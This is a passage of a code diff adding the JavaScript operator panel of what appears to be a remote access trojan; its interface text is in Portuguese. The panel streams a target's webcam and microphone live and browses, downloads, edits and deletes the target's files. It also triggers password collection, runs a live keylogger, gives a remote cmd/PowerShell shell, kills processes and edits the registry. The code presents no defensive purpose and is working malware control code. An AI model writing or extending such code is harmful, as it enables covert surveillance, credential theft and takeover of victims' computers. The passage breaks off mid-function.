+  const c = client();
+  if (!c) return;
+  $('camWho').textContent = (c.name || c.id) + ' Â· ' + (c.public_ip || '');
+  $('camSheet').classList.add('on');
+  startCam();
+}
+
+let camLast = 0; let camBusy = false;
+function startCam() {
+  stopCam();
+  const tick = async () => {
+    if (!$('camSheet').classList.contains('on') || camBusy) return;
+    camBusy = true;
+    const result = await run('webcam', {}, { quiet: true, timeout: 20000 });
+    camBusy = false;
+    if (result && result.data) {
+      $('camImg').src = 'data:' + (result.mime || 'image/bmp') + ';base64,' + result.data;
+      const now = Date.now();
+      if (camLast) $('camFps').textContent = ((now - camLast) / 1000).toFixed(1) + 's/frame';
+      camLast = now;
+      $('camInfo').textContent = 'capturando';
+      $('camImg').dataset.mime = result.mime || 'image/bmp';
+    } else {
+      $('camInfo').textContent = 'sem frame â€” camera ocupada ou ausente';
+    }
+  };
+  tick();
+  state.cam.timer = setInterval(tick, 1500);
+}
+
+function stopCam() {
+  if (state.cam.timer) clearInterval(state.cam.timer);
+  state.cam.timer = null;
+}
+
+$('camClose').onclick = () => { stopCam(); $('camSheet').classList.remove('on'); };
+$('camStop').onclick = () => { stopCam(); $('camInfo').textContent = 'parado'; };
+$('camShot').onclick = () => {
+  const src = $('camImg').src;
+  if (!src || !src.startsWith('data:')) return toast('nenhum frame para salvar', 'err');
+  const link = document.createElement('a');
+  link.href = src;
+  link.download = 'webcam-' + state.selected + '-' + Date.now() + '.bmp';
+  link.click();
+};
+
+/* ------------------------------------------------ microfone ao vivo */
+
+// microfone e keylogger precisam de poll curto; o modo rapido fica ligado
+// enquanto qualquer um dos dois estiver aberto.
+function syncFastMode() {
+  const on = Boolean((typeof mic !== 'undefined' && mic.live) ||
+                     (typeof kl !== 'undefined' && kl.live));
+  if (!state.selected) return;
+  api('/api/client/fast', 'POST', { client: state.selected, on }).catch(() => {});
+}
+
+const mic = { live: false, timer: null, ctx: null, next: 0, rate: 48000, chunks: [], busy: false };
+
+function openMic() {
+  const c = client();
+  if (!c) return;
+  $('micWho').textContent = (c.name || c.id) + ' Â· ' + (c.public_ip || '');
+  $('micSheet').classList.add('on');
+  $('micInfo').textContent = 'clique em "ao vivo"';
+}
+
+async function micStart() {
+  const started = await run('mic_start', {}, { quiet: true, timeout: 20000 });
+  if (!started || !started.ok) {
+    $('micInfo').textContent = 'nao consegui abrir o microfone do alvo';
+    return false;
+  }
+  mic.rate = started.rate || 48000;
+  $('micRate').textContent = mic.rate + ' Hz';
+  if (!mic.ctx) mic.ctx = new (window.AudioContext || window.webkitAudioContext)();
+  await mic.ctx.resume();
+  mic.next = mic.ctx.currentTime + 0.08;
+  mic.chunks = [];
+  mic.live = true;
+  syncFastMode();
+  $('micLive').textContent = 'parar';
+  $('micInfo').textContent = 'ao vivo';
+  micPump();
+  return true;
+}
+
+async function micPump() {
+  if (!mic.live || mic.busy) return;
+  mic.busy = true;
+  const chunk = await run('mic_chunk', {}, { quiet: true, timeout: 20000 });
+  mic.busy = false;
+  if (!mic.live) return;
+
+  if (chunk && chunk.frames > 0 && chunk.data) {
+    const raw = Uint8Array.from(atob(chunk.data), (ch) => ch.charCodeAt(0));
+    const samples = new Float32Array(raw.buffer, raw.byteOffset, Math.floor(raw.byteLength / 4));
+    const rate = chunk.rate || mic.rate;
+
+    const buffer = mic.ctx.createBuffer(1, samples.length, rate);
+    buffer.copyToChannel(samples, 0);
+    const source = mic.ctx.createBufferSource();
+    source.buffer = buffer;
+    source.connect(mic.ctx.destination);
+    if (mic.next < mic.ctx.currentTime) mic.next = mic.ctx.currentTime + 0.06;
+    source.start(mic.next);
+    mic.next += buffer.duration;
+
+    mic.chunks.push(samples);
+    if (mic.chunks.length > 400) mic.chunks.shift();
+
+    let sum = 0;
+    for (let i = 0; i < samples.length; i += 16) sum += samples[i] * samples[i];
+    const rms = Math.sqrt(sum / Math.max(1, samples.length / 16));
+    $('micLevel').style.width = Math.min(100, rms * 340) + '%';
+    drawWave(samples);
+  } else {
+    $('micLevel').style.width = '0%';
+  }
+  if (mic.live) mic.timer = setTimeout(micPump, 220);
+}
+
+function drawWave(samples) {
+  const canvas = $('micWave');
+  const ctx = canvas.getContext('2d');
+  const width = canvas.width;
+  const height = canvas.height;
+  ctx.clearRect(0, 0, width, height);
+  ctx.strokeStyle = 'rgba(96,165,250,.9)';
+  ctx.lineWidth = 1.4;
+  ctx.beginPath();
+  const step = Math.max(1, Math.floor(samples.length / width));
+  for (let x = 0; x < width; x++) {
+    const index = Math.min(samples.length - 1, x * step);
+    const value = samples[index] || 0;
+    const y = height / 2 - value * (height / 2 - 4);
+    if (x === 0) ctx.moveTo(x, y); else ctx.lineTo(x, y);
+  }
+  ctx.stroke();
+}
+
+function micStop() {
+  mic.live = false;
+  if (mic.timer) clearTimeout(mic.timer);
+  mic.timer = null;
+  $('micLive').textContent = 'ao vivo';
+  $('micInfo').textContent = 'parado';
+  $('micLevel').style.width = '0%';
+  syncFastMode();
+  fire('mic_stop', {});
+}
+
+function micToWav() {
+  const total = mic.chunks.reduce((sum, chunk) => sum + chunk.length, 0);
+  if (!total) return null;
+  const buffer = new ArrayBuffer(44 + total * 2);
+  const view = new DataView(buffer);
+  const write = (offset, text) => {
+    for (let i = 0; i < text.length; i++) view.setUint8(offset + i, text.charCodeAt(i));
+  };
+  write(0, 'RIFF');
+  view.setUint32(4, 36 + total * 2, true);
+  write(8, 'WAVE');
+  write(12, 'fmt ');
+  view.setUint32(16, 16, true);
+  view.setUint16(20, 1, true);
+  view.setUint16(22, 1, true);
+  view.setUint32(24, mic.rate, true);
+  view.setUint32(28, mic.rate * 2, true);
+  view.setUint16(32, 2, true);
+  view.setUint16(34, 16, true);
+  write(36, 'data');
+  view.setUint32(40, total * 2, true);
+  let offset = 44;
+  for (const chunk of mic.chunks) {
+    for (let i = 0; i < chunk.length; i++) {
+      const value = Math.max(-1, Math.min(1, chunk[i]));
+      view.setInt16(offset, value < 0 ? value * 0x8000 : value * 0x7fff, true);
+      offset += 2;
+    }
+  }
+  return new Blob([buffer], { type: 'audio/wav' });
+}
+
+$('micLive').onclick = () => { mic.live ? micStop() : micStart(); };
+$('micClose').onclick = () => { micStop(); $('micSheet').classList.remove('on'); };
+$('micSave').onclick = () => {
+  const blob = micToWav();
+  if (!blob) return toast('nada capturado ainda', 'err');
+  const url = URL.createObjectURL(blob);
+  const link = document.createElement('a');
+  link.href = url;
+  link.download = 'mic-' + state.selected + '-' + Date.now() + '.wav';
+  link.click();
+  URL.revokeObjectURL(url);
+};
+
+/* ------------------------------------------------ arquivos */
+function openFiles(path) {
+  const c = client();
+  if (!c) return;
+  $('fmWho').textContent = (c.name || c.id);
+  state.fm.history = [];
+  state.fm.index = -1;
+  $('fmSheet').classList.add('on');
+  loadFiles(path || '');
+}
+
+function fmNavigate(path) {
+  state.fm.history = state.fm.history.slice(0, state.fm.index + 1);
+  state.fm.history.push(path);
+  state.fm.index = state.fm.history.length - 1;
+  loadFiles(path, true);
+}
+
+function fmGo(step) {
+  const next = state.fm.index + step;
+  if (next < 0 || next >= state.fm.history.length) return;
+  state.fm.index = next;
+  loadFiles(state.fm.history[next], true);
+}
+
+function fmSyncButtons() {
+  $('fmBack').style.opacity = state.fm.index > 0 ? '1' : '.35';
+  $('fmFwd').style.opacity = state.fm.index < state.fm.history.length - 1 ? '1' : '.35';
+}
+
+async function loadFiles(path, fromHistory = false) {
+  $('fmList').innerHTML = '<div class="empty">carregando...</div>';
+  const result = await run('fs_list', { path }, { quiet: true, timeout: 20000 });
+  if (!result || !result.entries) {
+    $('fmList').innerHTML = '<div class="empty">sem acesso â€” agente offline</div>';
+    return;
+  }
+  state.fm.path = path || '';
+  if (!fromHistory) {
+    state.fm.history = state.fm.history.slice(0, state.fm.index + 1);
+    state.fm.history.push(state.fm.path);
+    state.fm.index = state.fm.history.length - 1;
+  }
+  fmSyncButtons();
+  $('fmCrumb').textContent = '/' + state.fm.path;
+  const rows = result.entries.map((entry) => `
+    <tr data-path="${esc(entry.path)}" data-dir="${entry.directory ? 1 : 0}" data-size="${Number(entry.size) || 0}">
+      <td class="fname">${entry.directory ? 'â€” ' : 'Â· '}${esc(entry.name)}</td>
+      <td class="fsize">${entry.directory ? 'dir' : human(entry.size)}</td>
+      <td class="row-actions" style="text-align:right">
+        ${entry.directory ? '' : '<button class="iconbtn" data-dl="1">baixar</button>'}
+        <button class="iconbtn danger" data-del="1">apagar</button>
+      </td>
+    </tr>`).join('');
+  $('fmList').innerHTML = `<table><tbody>${rows || '<tr><td class="empty">vazio</td></tr>'}</tbody></table>`;
+
+  $('fmList').querySelectorAll('tr[data-path]').forEach((row) => {
+    const path2 = row.dataset.path;
+    row.querySelector('.fname').onclick = () => {
+      if (row.dataset.dir === '1') loadFiles(path2);
+      else openEditor(path2);
+    };
+    const dl = row.querySelector('[data-dl]');
+    if (dl) dl.onclick = (event) => { event.stopPropagation(); downloadFile(path2, Number(row.dataset.size) || 0); };
+    const del = row.querySelector('[data-del]');
+    if (del) del.onclick = async (event) => {
+      event.stopPropagation();
+      askConfirm('apagar ' + path2 + '?', async () => {
+        const out = await run('fs_delete', { path: path2 }, { quiet: true, timeout: 20000 });
+        toast(out && out.ok ? 'apagado' : 'falhou ao apagar', out && out.ok ? 'ok' : 'err');
+        loadFiles(state.fm.path);
+      });
+    };
+  });
+}
+
+/* ------------------------------------------------ download em blocos */
+// O fs_download antigo carregava o arquivo inteiro (teto de 32 MB) e qualquer
+// falha perdia tudo. Agora o file manager baixa em blocos de 4 MB via
+// fs_download_range, monta o arquivo no navegador e guarda o progresso por
+// (alvo+path) no localStorage, com os blocos no IndexedDB para sobreviver a
+// um reload da aba. O menu TOOLS nao muda: o fs_download continua existindo.
+const DL_CHUNK = 4 * 1024 * 1024;
+const DL_MEM = new Map();   // key -> Uint8Array[] da tentativa atual
+
+function dlKey(path) { return 'twoplayers_dl:' + (state.selected || '') + '|' + path; }
+
+function dlRecord(path) {
+  try {
+    const dado = JSON.parse(localStorage.getItem(dlKey(path)) || 'null');
+    if (dado && Number(dado.offset) > 0 && Number(dado.parts) > 0) return dado;
+  } catch (erro) { /* storage bloqueado */ }
+  return null;
+}
+
+function dlSaveRecord(path, nome, offset, parts, total) {
+  const dado = { path, name: nome, offset, parts, size: total || 0, ts: Date.now() };
+  try { localStorage.setItem(dlKey(path), JSON.stringify(dado)); } catch (erro) { /* cota */ }
+  return dado;
+}
+
+function dlForget(path, count = 0) {
+  const key = dlKey(path);
+  try { localStorage.removeItem(dlKey(path)); } catch (erro) { /* sem storage */ }
+  DL_MEM.delete(key);
+  dlWipeParts(key, count).catch(() => {});
+}
+
+// IndexedDB guarda os blocos: 4 MB em base64 nao cabe no localStorage (~5 MB).
+function dlDb() {
+  return new Promise((resolve, reject) => {
+    if (!window.indexedDB) { reject(new Error('sem indexedDB')); return; }
+    const req = indexedDB.open('2players_downloads', 1);
+    req.onupgradeneeded = () => {
+      if (!req.result.objectStoreNames.contains('parts')) req.result.createObjectStore('parts');
+    };
+    req.onsuccess = () => resolve(req.result);
+    req.onerror = () => reject(req.error);
+  });
+}
+
+async function dlPutPart(key, index, bytes) {
+  try {
+    const db = await dlDb();
+    await new Promise((resolve, reject) => {
+      const tx = db.transaction('parts', 'readwrite');
+      tx.objectStore('parts').put(bytes, key + '#' + index);
+      tx.oncomplete = resolve;
+      tx.onerror = () => reject(tx.error);
+    });
+    db.close();
+  } catch (erro) { /* sem persistencia: a memoria cobre a sessao */ }
+}
+
+async function dlGetParts(key, count) {
+  const db = await dlDb();
+  const partes = [];
+  try {
+    for (let i = 0; i < count; i += 1) {
+      const valor = await new Promise((resolve, reject) => {
+        const tx = db.transaction('parts', 'readonly');
+        const req = tx.objectStore('parts').get(key + '#' + i);
+        req.onsuccess = () => resolve(req.result || null);
+        req.onerror = () => reject(req.error);
+      });
+      if (!valor) return null;
+      partes.push(valor instanceof Uint8Array ? valor : new Uint8Array(valor));
+    }
+  } finally {
+    db.close();
+  }
+  return partes;
+}
+
+async function dlWipeParts(key, count) {
+  if (!count) return;
+  try {
+    const db = await dlDb();
+    await new Promise((resolve, reject) => {
+      const tx = db.transaction('parts', 'readwrite');
+      const store = tx.objectStore('parts');
+      for (let i = 0; i < count; i += 1) store.delete(key + '#' + i);
+      tx.oncomplete = resolve;
+      tx.onerror = () => reject(tx.error);
+    });
+    db.close();
+  } catch (erro) { /* sem indexedDB */ }
+}
+
+function dlSoma(partes) { return partes.reduce((n, p) => n + p.byteLength, 0); }
+
+function dlProgressBar(nome) {
+  const box = $('toasts');
+  const el = document.createElement('div');
+  el.className = 'toast';
+  el.style.cssText = 'display:flex;align-items:center;gap:10px;max-width:460px;pointer-events:auto';
+  const texto = document.createElement('span');
+  texto.textContent = 'baixando ' + nome + ' â€” 0%';
+  el.appendChild(texto);
+  if (box) box.appendChild(el);
+  return { el, texto };
+}
+
+function dlPaint(barra, nome, baixado, total) {
+  if (!barra || !barra.el.isConnected) return;
+  let conta = human(baixado);
+  if (total > 0) {
+    const pct = Math.min(100, Math.floor((baixado / total) * 100));
+    conta = pct + '% (' + conta + ' de ' + human(total) + ')';
+  }
+  barra.texto.textContent = 'baixando ' + nome + ' â€” ' + conta;
+}
+
+function dlAskResume(path, nome, total, record) {
+  const box = $('toasts');
+  if (!box || !record) return dlStart(path, nome, 0, total, null);
+  const el = document.createElement('div');
+  el.className = 'toast';
+  el.style.cssText = 'display:flex;align-items:center;gap:10px;max-width:480px;pointer-events:auto';
+  const texto = document.createElement('span');
+  texto.textContent = 'download de ' + nome + ' parou em ' + human(record.offset) + ' â€” continuar de onde parou?';
+  const retomar = document.createElement('button');
+  retomar.textContent = 'retomar';
+  retomar.style.cssText = 'background:#16a34a;color:#fff;border:0;border-radius:8px;padding:6px 10px;cursor:pointer;font-size:12px;white-space:nowrap';
+  retomar.onclick = () => { el.remove(); dlStart(path, nome, record.offset, total, record); };
+  const recomecar = document.createElement('button');
+  recomecar.textContent = 'recomecar';
+  recomecar.style.cssText = 'background:transparent;color:#94a3b8;border:1px solid rgba(255,255,255,.2);border-radius:8px;padding:6px 10px;cursor:pointer;font-size:12px;white-space:nowrap';
+  recomecar.onclick = () => { el.remove(); dlForget(path, record.parts); dlStart(path, nome, 0, total, null); };
+  el.append(texto, retomar, recomecar);
+  box.appendChild(el);
+  setTimeout(() => el.remove(), 20000);
+}
+
+async function downloadFile(path, total = 0) {
+  const nome = path.split(/[\\/]/).pop() || 'arquivo';
+  const record = dlRecord(path);
+  if (record) return dlAskResume(path, nome, total || record.size || 0, record);
+  return dlStart(path, nome, 0, total, null);
+}
+
+async function dlStart(path, nome, startOffset, total, record) {
+  const key = dlKey(path);
+  let partes = [];
+  let offset = 0;
+  if (startOffset > 0 && record && Number(record.offset) === startOffset) {
+    let guardadas = DL_MEM.get(key);
+    if (!guardadas || dlSoma(guardadas) !== startOffset) {
+      try { guardadas = await dlGetParts(key, Number(record.parts)); }
+      catch (erro) { guardadas = null; }
+    }
+    if (guardadas && guardadas.length === Number(record.parts) &&
+        dlSoma(guardadas) === startOffset) {
+      partes = guardadas;
+      offset = startOffset;
+    } else {
+      dlForget(path, Number(record.parts));   // sem os blocos nao da para retomar
+    }
+  }
+  DL_MEM.set(key, partes);
+  const barra = dlProgressBar(nome);
+  const falhar = (motivo) => {
+    barra.el.remove();
+    if (offset > 0) {
+      dlSaveRecord(path, nome, offset, partes.length, total);
+      toast('download de ' + nome + ' parou â€” ' + motivo, 'err');
+      dlAskResume(path, nome, total, dlRecord(path));
+    } else {
+      toast('download falhou â€” ' + motivo, 'err');
+    }
+  };
+  for (;;) {
+    const falta = total > offset ? total - offset : DL_CHUNK;
+    const pedido = Math.max(1, Math.min(DL_CHUNK, falta));
+    const out = await run('fs_download_range', { path, offset, length: pedido },
+                          { quiet: true, timeout: 120000 });
+    if (!out || !out.ok || typeof out.data !== 'string') {
+      falhar(out && out.error ? String(out.error) : 'sem resposta');
+      return;
+    }
+    let bytes;
+    try {
+      bytes = out.data ? Uint8Array.from(atob(out.data), (ch) => ch.charCodeAt(0))
+                       : new Uint8Array(0);
+    } catch (erro) {
+      falhar('bloco corrompido');
+      return;
+    }
+    if (bytes.byteLength > 0) {
+      partes.push(bytes);
+      offset += bytes.byteLength;
+      DL_MEM.set(key, partes);
+      await dlPutPart(key, partes.length - 1, bytes);
+    }
+    dlPaint(barra, nome, offset, total);
+    if (out.eof || bytes.byteLength === 0) break;
+  }
+  barra.el.remove();
+  const blob = new Blob(partes, { type: 'application/octet-stream' });
+  const url = URL.createObjectURL(blob);
+  const link = document.createElement('a');
+  link.href = url;
+  link.download = nome;          // nome original preservado
+  document.body.appendChild(link);
+  link.click();
+  link.remove();
+  setTimeout(() => URL.revokeObjectURL(url), 60000);
+  dlForget(path, partes.length);
+  toast('baixado ' + nome + ' (' + human(offset) + ')', 'ok');
+}
+
+async function openEditor(path) {
+  const result = await run('fs_read', { path }, { quiet: true, timeout: 20000 });
+  if (!result || !result.ok) return toast('nao consegui ler', 'err');
+  if (!result.text) return toast('arquivo binario', 'err');
+  $('edTitle').textContent = path;
+  $('edText').value = result.content || '';
+  $('edText').dataset.path = path;
+  $('edSheet').classList.add('on');
+}
+
+$('edSave').onclick = async () => {
+  const path = $('edText').dataset.path;
+  if (!path) return;
+  const result = await run('fs_write', { path, content: $('edText').value }, { quiet: true, timeout: 25000 });
+  toast(result && result.ok ? 'salvo' : 'falhou', result && result.ok ? 'ok' : 'err');
+  $('edSheet').classList.remove('on');
+};
+$('edClose').onclick = () => $('edSheet').classList.remove('on');
+$('fmClose').onclick = () => $('fmSheet').classList.remove('on');
+$('fmBack').onclick = () => fmGo(-1);
+$('fmFwd').onclick = () => fmGo(1);
+$('fmRoot').onclick = () => fmNavigate('');
+$('fmUp').onclick = () => {
+  if (!state.fm.path) return;
+  const parts = state.fm.path.split('/').filter(Boolean);
+  parts.pop();
+  fmNavigate(parts.join('/'));
+};
+$('fmMkdir').onclick = async () => {
+  const name = prompt('nome da pasta');
+  if (!name) return;
+  const path = (state.fm.path ? state.fm.path + '/' : '') + name;
+  const out = await run('fs_mkdir', { path }, { quiet: true, timeout: 15000 });
+  toast(out && out.ok ? 'pasta criada' : 'falhou', out && out.ok ? 'ok' : 'err');
+  loadFiles(state.fm.path);
+};
+
+const human = (bytes) => {
+  const v = Number(bytes) || 0;
+  if (v < 1024) return v + ' B';
+  if (v < 1048576) return (v / 1024).toFixed(1) + ' KB';
+  return (v / 1048576).toFixed(1) + ' MB';
+};
+
+/* ------------------------------------------------ acoes do menu */
+async function getPasswords() {
+  toast('coleta disparada â€” abre o Manager em alguns segundos');
+  await run('collect', {}, { quiet: true, timeout: 8000 });
+  setTimeout(() => openFiles(''), 2500);
+}
+
+async function toggleKeylog() {
+  const on = !kl.live;
+  askConfirm(on ? 'ligar o keylogger neste alvo?' : 'desligar o keylogger?', async () => {
+    const out = await run(on ? 'keylog_start' : 'keylog_stop', {}, { quiet: true, timeout: 20000 });
+    toast((on ? 'keylogger ligado' : 'keylogger desligado') + (out && out.ok ? '' : ' (falhou)'),
+          out && out.ok ? 'ok' : 'err');
+  });
+}
+
+async function removeClient() {
+  const c = client();
+  if (!c) return;
+  askConfirm('remover ' + (c.name || c.id) + ' do painel? o disco do alvo nao e tocado.', async () => {
+    await api('/api/agent/delete', 'POST', { client: state.selected });
+    state.selected = '';
+    refreshClients();
+  });
+}
+
+/* ------------------------------------------------ shell / powershell */
+let shellMode = 'cmd';
+let shellBusy = false;
+
+function openShell(mode) {
+  const c = client();
+  if (!c) return;
+  shellMode = mode;
+  $('shTitle').textContent = mode === 'ps' ? 'PowerShell' : 'Remote Shell';
+  $('shWho').textContent = c.name || c.id;
+  $('shOut').textContent = mode === 'ps'
+    ? 'PowerShell â€” cada linha roda isolada, saida volta aqui.'
+    : 'cmd â€” cada linha roda isolada, saida volta aqui.';
+  $('shIn').placeholder = mode === 'ps' ? 'Get-Process | Select -First 5' : 'whoami /all';
+  $('shSheet').classList.add('on');
+  setTimeout(() => $('shIn').focus(), 60);
+}
+
+/* saida do powershell/cmd em UTF-8 para acento nao virar "?" */
+const PS_UTF8 = '[Console]::OutputEncoding=[Text.Encoding]::UTF8;';
+const CMD_UTF8 = 'chcp 65001>nul & ';
+function psWrap(script) { return PS_UTF8 + script; }
+function cmdWrap(command) { return CMD_UTF8 + command; }
+
+async function shellExec() {
+  const command = $('shIn').value.trim();
+  if (!command || shellBusy) return;
+  shellBusy = true;
+  $('shIn').value = '';
+  const out = $('shOut');
+  out.textContent += '\n\n> ' + command + '\n';
+  const result = shellMode === 'ps'
+    ? await run('powershell', { script: psWrap(command) }, { quiet: true, timeout: 60000 })
+    : await run('shell', { command: cmdWrap(command) }, { quiet: true, timeout: 60000 });
+  if (!result) {
+    out.textContent += '(sem resposta â€” agente offline)';
+  } else if (typeof result.output === 'string') {
+    out.textContent += result.output.replace(/\r/g, '');
+  } else {
+    out.textContent += JSON.stringify(result);
+  }
+  out.scrollTop = out.scrollHeight;
+  shellBusy = false;
+  $('shIn').focus();
+}
+
+$('shRun').onclick = shellExec;
+$('shIn').onkeydown = (event) => { if (event.key === 'Enter') { event.preventDefault(); shellExec(); } };
+$('shClear').onclick = () => { $('shOut').textContent = 'â€”'; };
+$('shClose').onclick = () => $('shSheet').classList.remove('on');
+
+/* ------------------------------------------------ processos */
+async function openProc() {
+  const c = client();
+  if (!c) return;
+  $('procWho').textContent = c.name || c.id;
+  $('procSheet').classList.add('on');
+  loadProcs();
+}
+
+async function loadProcs() {
+  $('procList').innerHTML = '<div class="empty">carregando...</div>';
+  const result = await run('proc_list', {}, { quiet: true, timeout: 25000 });
+  if (!result || !result.processes) {
+    $('procList').innerHTML = '<div class="empty">sem acesso</div>';
+    return;
+  }
+  const list = result.processes.slice().sort((a, b) => a.name.localeCompare(b.name));
+  $('procList').innerHTML = `<table><thead><tr>
+    <th>pid</th><th>nome</th><th>threads</th><th>caminho</th><th></th></tr></thead><tbody>${
+    list.map((p) => `<tr>
+      <td class="mono dim">${p.pid}</td>
+      <td><b>${esc(p.name)}</b></td>
+      <td class="dim">${p.threads}</td>
+      <td class="mono dim" style="max-width:420px;overflow:hidden;text-overflow:ellipsis">${esc(p.path || 'â€”')}</td>
+      <td style="text-align:right;white-space:nowrap">
+        <button class="iconbtn" data-susp="${p.pid}">suspender</button>
+        <button class="act danger" data-kill="${p.pid}" style="padding:5px 9px">matar</button>
+      </td></tr>`).join('')}</tbody></table>`;
+
+  $('procList').querySelectorAll('[data-kill]').forEach((button) => {
+    button.onclick = async () => {
+      const pid = Number(button.dataset.kill);
+      askConfirm('matar pid ' + pid + '?', async () => {
+        const out = await run('proc_kill', { pid }, { quiet: true, timeout: 15000 });
+        toast(out && out.ok ? 'pid ' + pid + ' morto' : 'falhou', out && out.ok ? 'ok' : 'err');
+        loadProcs();
+      });
+    };
+  });
+  $('procList').querySelectorAll('[data-susp]').forEach((button) => {
+    button.onclick = async () => {
+      const pid = Number(button.dataset.susp);
+      const out = await run('proc_suspend', { pid, suspend: true }, { quiet: true, timeout: 15000 });
+      toast(out && out.ok ? 'pid ' + pid + ' suspenso' : 'falhou', out && out.ok ? 'ok' : 'err');
+    };
+  });
+}
+$('procRefresh').onclick = loadProcs;
+$('procClose').onclick = () => $('procSheet').classList.remove('on');
+
+/* ------------------------------------------------ registro */
+async function openReg() {
+  const c = client();
+  if (!c) return;
+  $('regWho').textContent = c.name || c.id;
+  $('regSheet').classList.add('on');
+  loadReg($('regPath').value.trim());
+}
+
+async function loadReg(path) {
+  $('regList').innerHTML = '<div class="empty">lendo...</div>';
+  const result = await run('registry', { action: 'enum', path }, { quiet: true, timeout: 20000 });
+  if (!result || !result.values) {
+    $('regList').innerHTML = '<div class="empty">chave ausente ou sem acesso</div>';
+    return;
+  }
+  if (!result.values.length) {
+    $('regList').innerHTML = '<div class="empty">chave vazia</div>';
+    return;
+  }
+  $('regList').innerHTML = `<table><thead><tr><th>nome</th><th>tipo</th><th>valor</th><th></th></tr></thead><tbody>${
+    result.values.map((v) => `<tr>
+      <td class="mono"><b>${esc(v.name || '(padrao)')}</b></td>
+      <td class="dim">${v.type}</td>
+      <td class="mono dim" style="max-width:460px;overflow:hidden;text-overflow:ellipsis">${esc(v.value)}</td>
+      <td style="text-align:right"><button class="act danger" data-regdel="${esc(v.name)}" style="padding:5px 9px">apagar</button></td>
+    </tr>`).join('')}</tbody></table>`;
+  $('regList').querySelectorAll('[data-regdel]').forEach((button) => {
+    button.onclick = async () => {
+      const name = button.dataset.regdel;
+      askConfirm('apagar valor "' + name + '"?', async () => {
+        await run('registry', { action: 'delete', path, name }, { quiet: true, timeout: 15000 });
+        loadReg(path);
+      });
+    };
+  });
+}
+
+$('regLoad').onclick = () => loadReg($('regPath').value.trim());
+$('regSet').onclick = async () => {
+  const path = $('regPath').value.trim();
+  const name = $('regName').value.trim();
+  const value = $('regValue').value;
+  if (!path || !name) return toast('informe caminho e nome', 'err');
+  const out = await run('registry', { action: 'set', path, name, value }, { quiet: true, timeout: 15000 });
+  toast(out && out.ok ? 'gravado' : 'falhou', out && out.ok ? 'ok' : 'err');
+  $('regName').value = ''; $('regValue').value = '';
+  loadReg(path);
+};
+$('regClose').onclick = () => $('regSheet').classList.remove('on');
+
+/* ------------------------------------------------ keylogger ao vivo */
+const kl = { live: false, timer: null, rows: [], text: '', count: 0, busy: false, disk: false };
+
+function openKeylog() {
+  const c = client();
+  if (!c) return;
+  $('klWho').textContent = (c.name || c.id) + ' Â· ' + (c.public_ip || '');
+  $('klSheet').classList.add('on');
+  if (!kl.live) klStart();
+}
+
+async function klStart() {
+  const started = await run('keylog_live_start', {}, { quiet: true, timeout: 20000 });
+  if (!started || !started.ok) {
+    $('klList').innerHTML = '<div class="empty">nao consegui instalar o hook no alvo'
+      + (started && started.error ? ' (erro ' + started.error + ')' : '') + '</div>';
+    return;
+  }
+  kl.live = true;
+  $('klToggle').textContent = 'desligar';
+  $('klToggle').classList.add('on');
+  $('klList').innerHTML = '<div class="empty">aguardando teclas...</div>';
+  klPump();
+}
+
+async function klPump() {
+  if (!kl.live || kl.busy) return;
+  kl.busy = true;
+  const result = await run('keylog_live_read', {}, { quiet: true, timeout: 15000 });
+  kl.busy = false;
+  if (!kl.live) return;
+  if (result && result.events && result.events.length) {
+    if (kl.rows.length === 0) $('klList').innerHTML = '';
+    for (const event of result.events) {
+      kl.rows.push(event);
+      kl.count++;
+      if (event.key === 'Enter') kl.text += '\n';
+      else if (event.key === 'Backspace') kl.text = kl.text.slice(0, -1);
+      else if (event.key === 'Tab') kl.text += '\t';
+      else if (event.key === 'Space') kl.text += ' ';
+      else if (event.key.length === 1) kl.text += event.key;
+      appendKeyRow(event);
+    }
+    while (kl.rows.length > 900) {
+      kl.rows.shift();
+      const first = $('klList').querySelector('tbody tr');
+      if (first) first.remove();
+    }
+    $('klCount').textContent = kl.count + ' teclas';
+    $('klText').textContent = kl.text.slice(-4000) || 'â€”';
+    const box = $('klList');
+    box.scrollTop = box.scrollHeight;
+  }
+  if (kl.live) kl.timer = setTimeout(klPump, 450);
+}
+
+function appendKeyRow(event) {
+  let body = $('klList').querySelector('tbody');
+  if (!body) {
+    $('klList').innerHTML = '<table><thead><tr><th style="width:90px">hora</th><th style="width:150px">tecla</th><th>janela</th></tr></thead><tbody></tbody></table>';
+    body = $('klList').querySelector('tbody');
+  }
+  const row = document.createElement('tr');
+  const time = new Date().toLocaleTimeString('pt-BR');
+  const label = event.key === ' ' ? 'Space' : event.key;
+  row.innerHTML = `<td class="mono dim">${esc(time)}</td>
+    <td><span class="pill">${esc(label)}</span></td>
+    <td class="dim" style="max-width:520px;overflow:hidden;text-overflow:ellipsis">${esc(event.win || '')}</td>`;
+  body.appendChild(row);
+}
+
+function klStop() {
+  kl.live = false;
+  if (kl.timer) clearTimeout(kl.timer);
+  kl.timer = null;
+  $('klToggle').textContent = 'ligar';
+  $('klToggle').classList.remove('on');
+  fire('keylog_live_stop', {});
+}
+
+$('klToggle').onclick = () => { kl.live ? klStop() : klStart(); };
+$('klClose').onclick = () => { klStop(); $('klSheet').classList.remove('on'); };
+$('klClear').onclick = () => {
+  kl.rows = []; kl.text = ''; kl.count = 0;
+  $('klList').innerHTML = '<div class="empty">limpo</div>';
+  $('klText').textContent = 'â€”';
+  $('klCount').textContent = '0 teclas';
+};
+$('klSave').onclick = () => {
+  if (!kl.rows.length) return toast('nada capturado ainda', 'err');
+  const lines = kl.rows.map((e) => `[${new Date(Number(e.t)).toLocaleString('pt-BR')}] ${e.key}\t${e.win || ''}`);
+  const blob = new Blob([lines.join('\r\n') + '\r\n\r\n--- texto ---\r\n' + kl.text], { type: 'text/plain' });
+  const url = URL.createObjectURL(blob);
+  const link = document.createElement('a');
+  link.href = url;
+  link.download = 'keylog-' + state.selected + '-' + Date.now() + '.txt';
+  link.click();
+  URL.revokeObjectURL(url);
+};
+$('klDisk').onclick = async () => {
+  const out = await run(kl.disk ? 'keylog_stop' : 'keylog_start', {}, { quiet: true, timeout: 25000 });
+  kl.disk = !kl.disk;
+  $('klDisk').textContent = 'disco: ' + (kl.disk ? 'on' : 'off');
+  toast(kl.disk ? 'keylogger em disco ligado' : 'keylogger em disco desligado',
+        out && out.ok ? 'ok' : 'err');
+};
+
+/* ------------------------------------------------ chat */
+function openChat() {
+  const c = client();
+  if (!c) return;
+  $('chatWho').textContent = c.name || c.id;
+  $('chatText').value = '';
+  $('chatSheet').classList.add('on');
+  $('chatText').focus();
+}
+$('chatClose').onclick = () => $('chatSheet').classList.remove('on');
+$('chatSend').onclick = async () => {
+  const text = $('chatText').value.trim();
+  if (!text) return;
